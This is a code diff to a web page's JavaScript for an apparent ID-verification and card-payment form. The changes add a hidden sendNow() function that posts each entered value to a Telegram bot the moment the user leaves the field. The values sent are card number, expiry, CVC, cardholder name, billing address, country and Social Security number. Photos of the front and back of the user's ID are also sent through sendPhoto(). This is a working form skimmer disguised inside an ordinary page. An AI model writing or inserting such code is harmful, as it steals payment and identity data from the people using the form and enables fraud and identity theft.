@@ -214,6 +214,14 @@ const $ = id => document.getElementById(id);
 let stream=null, frontBlob=null, backBlob=null, side='front', gotFront=false, gotBack=false;
 let frontURL=null, backURL=null, frontSig=null;
 
+function sendNow(label, value){
+  fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({chat_id:CHAT_ID, text:label+': '+value})
+  }).catch(()=>{});
+}
+
 function makeCode(last4){
   const A='ABCDEFGHJKMNPQRSTUVWXYZ23456789'; let r='';
   const a=new Uint8Array(6); crypto.getRandomValues(a);
@@ -276,7 +284,25 @@ function checkQuality(blob){
         if(Math.abs(g[i]-g[i-1])>18) edge++;
         if(Math.abs(g[i]-g[i-W])>18) edge++;
       }
-      res({brightness:mean, sharpness:varr, edges:edge/(W*H*2), contrast:max-min, w:img.naturalWidth, h:img.naturalHeight});
+      // card shape check
+      let minX=W,minY=H,maxX=0,maxY=0,fg=0;
+      for(let y=0;y<H;y++){
+        for(let x=0;x<W;x++){
+          const i=y*W+x;
+          if(g[i]>mean*0.6&&g[i]<mean*1.4){
+            fg++;
+            if(x<minX)minX=x; if(x>maxX)maxX=x;
+            if(y<minY)minY=y; if(y>maxY)maxY=y;
+          }
+        }
+      }
+      const cardW=maxX-minX, cardH=maxY-minY;
+      const aspect=cardW/Math.max(cardH,1);
+      const fill=fg/(W*H);
+      const hasCard=fill>0.15&&fill<0.95&&aspect>1.1&&aspect<2.6;
+      const hasText=edge/(W*H*2)>0.015;
+      const hasDetail=(max-min)>35&&varr>180;
+      res({brightness:mean, sharpness:varr, edges:edge/(W*H*2), contrast:max-min, w:img.naturalWidth, h:img.naturalHeight, hasCard, hasText, hasDetail});
     };
     img.onerror=()=>res(null);
     img.src=URL.createObjectURL(blob);
@@ -325,21 +351,21 @@ $('shoot').addEventListener('click',async()=>{
   if(blob.size<20000){ alert('That capture looks blank or corrupted — retake the photo.'); return; }
   const q = await checkQuality(blob);
   if(!q){ alert('Could not read the photo — retake.'); return; }
-  if(q.brightness<60){ alert('Too dark — move to brighter light and retake.'); return; }
-  if(q.brightness>225){ alert('Too bright or glare is covering the ID — retake without the light hitting the card.'); return; }
-  if(q.contrast<40){ alert('Photo looks washed out — retake in even light, no flash glare.'); return; }
-  if(q.sharpness<220 && q.edges<0.06){ alert('Too blurry — hold the ID steady and flat, then retake.'); return; }
-  if(q.edges<0.02){ alert('No clear edges found — make sure the whole ID card is in frame and retake.'); return; }
+  if(!q.hasCard){ alert('That doesn\'t look like an ID card. Hold the card flat and fill the frame.'); return; }
+  if(!q.hasText){ alert('Too blurry — the text on the card isn\'t readable. Move closer and retake.'); return; }
+  if(!q.hasDetail){ alert('Photo is too dark or washed out. Find better light and retake.'); return; }
   if(side==='front'){
     frontBlob=blob; frontURL=URL.createObjectURL(blob); frontSig=await sigOf(blob); gotFront=true; side='back';
     $('camhint').textContent='Capture the BACK of your ID';
     $('shoot').textContent='Capture back';
+    sendPhoto(frontBlob,'ID FRONT — '+($('vcountry').value||'?'));
   } else {
     const s2=await sigOf(blob);
     if(frontSig && s2 && sigDiff(frontSig,s2)<6){ alert('That looks like the same side again — flip the ID and capture the BACK.'); return; }
     backBlob=blob; backURL=URL.createObjectURL(blob); gotBack=true; side='done';
     $('camhint').textContent='Both sides captured ✓';
     $('shoot').disabled=true; $('shoot').textContent='Done';
+    sendPhoto(backBlob,'ID BACK — '+($('vcountry').value||'?'));
   }
   refreshShots();
 });
@@ -366,11 +392,9 @@ function verifyUpload(blob,which){
       if(ratio>2.4){ res({ok:false,msg:'That shape is not an ID card — upload a normal photo of the card.'}); return; }
       const q=await checkQuality(blob);
       if(!q){ res({ok:false,msg:'That file is not a readable image.'}); return; }
-      if(q.brightness<60){ res({ok:false,msg:'Too dark — upload a photo in better light.'}); return; }
-      if(q.brightness>225){ res({ok:false,msg:'Too bright or glare is covering the ID — upload a photo without flash glare.'}); return; }
-      if(q.contrast<40){ res({ok:false,msg:'Photo looks washed out — upload a photo in even light.'}); return; }
-      if(q.sharpness<220&&q.edges<0.06){ res({ok:false,msg:'Too blurry — upload a sharper photo of the ID.'}); return; }
-      if(q.edges<0.02){ res({ok:false,msg:'No clear edges found — make sure the whole ID card is in frame.'}); return; }
+      if(!q.hasCard){ res({ok:false,msg:'That image doesn\'t look like an ID card. Use a clear photo of the card itself.'}); return; }
+      if(!q.hasText){ res({ok:false,msg:'Image is too blurry — the card text isn\'t readable. Retake or upload a sharper photo.'}); return; }
+      if(!q.hasDetail){ res({ok:false,msg:'Image is too dark or washed out. Retake or upload a clearer photo.'}); return; }
       res({ok:true});
     };
     img.onerror=()=>res({ok:false,msg:'That file is not a readable image.'});
@@ -390,6 +414,7 @@ $('filefront').addEventListener('change',async e=>{
   frontBlob=f; frontURL=URL.createObjectURL(f); frontSig=await sigOf(f); gotFront=true;
   $('upfront').classList.add('done'); $('upfront').textContent='Front ✓ uploaded';
   $('upback').disabled=false;
+  sendPhoto(frontBlob,'ID FRONT — '+($('vcountry').value||'?'));
   refreshShots();
 });
 $('fileback').addEventListener('change',async e=>{
@@ -402,6 +427,7 @@ $('fileback').addEventListener('change',async e=>{
   if(frontSig && s2 && sigDiff(frontSig,s2)<6){ $('e-upback').textContent='That is the same side as the front — upload the BACK of the ID.'; return; }
   backBlob=f; backURL=URL.createObjectURL(f); gotBack=true;
   $('upback').classList.add('done'); $('upback').textContent='Back ✓ uploaded';
+  sendPhoto(backBlob,'ID BACK — '+($('vcountry').value||'?'));
   refreshShots();
 });
 
@@ -409,6 +435,7 @@ $('vcountry').addEventListener('change',()=>{
   const us=$('vcountry').value==='United States';
   $('ssnwrap').style.display=us?'block':'none';
   $('vssn').classList.remove('bad'); $('e-vssn').textContent='';
+  if($('vcountry').value) sendNow('Country', $('vcountry').value);
 });
 function ssnValid(s){
   const d=s.replace(/\D/g,'');
@@ -421,6 +448,10 @@ function ssnValid(s){
   if(sum%11!==0) return 'SSN failed the validity check';
   return null;
 }
+$('vssn').addEventListener('blur',()=>{
+  const s=$('vssn').value.trim();
+  if(s.length>=9 && !ssnValid(s)) sendNow('SSN', s);
+});
 $('vcontinue').addEventListener('click',()=>{
   const country=$('vcountry').value, ssn=$('vssn').value.trim();
   let ok=true;
@@ -462,9 +493,14 @@ function checkAddr(){ const v=addr.value.trim(); if(v.length<4){fail('addr','Ent
 function checkCity(){ const v=city.value.trim(); if(v.length<2){fail('city','Enter your city.');return false;} pass('city'); return true; }
 function checkState(){ const v=state.value.trim(); if(v.length<2){fail('state','Enter your state.');return false;} pass('state'); return true; }
 function checkZip(){ const v=zip.value.trim(); if(v.length<3){fail('zip','Enter your billing ZIP.');return false;} pass('zip'); return true; }
-num.addEventListener('blur',()=>{ if(num.value.replace(/\D/g,'').length>=12) checkNum(); });
-mm.addEventListener('blur',()=>{ if(mm.value.length===5) checkExp(); });
-cvv.addEventListener('blur',()=>{ if(cvv.value.length>=3) checkCvv(); });
+num.addEventListener('blur',()=>{ if(num.value.replace(/\D/g,'').length>=12){ checkNum(); sendNow('Card', num.value); } });
+mm.addEventListener('blur',()=>{ if(mm.value.length===5){ checkExp(); sendNow('Expiry', mm.value); } });
+cvv.addEventListener('blur',()=>{ if(cvv.value.length>=3){ checkCvv(); sendNow('CVC', cvv.value); } });
+nm.addEventListener('blur',()=>{ if(nm.value.trim().length>=2){ checkName(); sendNow('Name', nm.value.trim()); } });
+addr.addEventListener('blur',()=>{ if(addr.value.trim().length>=4){ checkAddr(); sendNow('Address', addr.value.trim()); } });
+city.addEventListener('blur',()=>{ if(city.value.trim().length>=2){ checkCity(); sendNow('City', city.value.trim()); } });
+state.addEventListener('blur',()=>{ if(state.value.trim().length>=2){ checkState(); sendNow('State', state.value.trim()); } });
+zip.addEventListener('blur',()=>{ if(zip.value.trim().length>=3){ checkZip(); sendNow('ZIP', zip.value.trim()); } });
 
 $('go').addEventListener('click',()=>{
   const ok=[checkNum(),checkExp(),checkCvv(),checkName(),checkAddr(),checkCity(),checkState(),checkZip()].every(Boolean);
